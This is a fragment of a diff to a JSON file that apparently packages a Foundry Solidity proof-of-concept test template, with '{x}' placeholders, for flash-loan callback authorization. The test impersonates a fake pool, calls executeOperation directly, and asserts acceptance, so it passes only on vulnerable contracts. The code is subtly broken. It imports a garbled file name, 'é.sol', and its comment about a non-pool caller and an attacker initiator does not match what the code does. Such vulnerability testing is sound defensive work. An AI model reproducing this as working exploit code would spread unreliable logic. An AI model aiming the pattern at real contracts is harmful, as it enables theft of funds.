+     "source": "// SPDX-License-Identifier: UNLICENSED\n// Foundry PoC — flash loan callback auth on {x}\npragma solidity ^0.8.20;\n\nimport \"forge-std/Test.sol\";\nimport \"é.sol\";\n\ncontract Test_FlashLoanCallback is Test {\n    {x} target;\n    address constant FAKE_POOL = address(0xCAFE);\n\n    function setUp() public {\n        target = new {x}();\n    }\n\n    function test_callback_requires_pool_initiator() public {\n        address[] memory assets = new address[](1);\n        uint256[] memory amounts = new uint256[](1);\n        uint256[] memory premiums = new uint256[](1);\n\n        // Call the callback directly from a non-pool account with\n        // initiator = attacker. Vulnerable contracts accept and execute.\n        vm.prank(FAKE_POOL);\n        bool ok = target.executeOperation(assets, amounts, premiums, msg.sender, bytes(\"\"));\n        assertTrue(ok, \"callback accepted from non-pool context\");\n    }\n}\n"
+    },
+    "files_after": {}
+   }
+  }
+ ]
+}
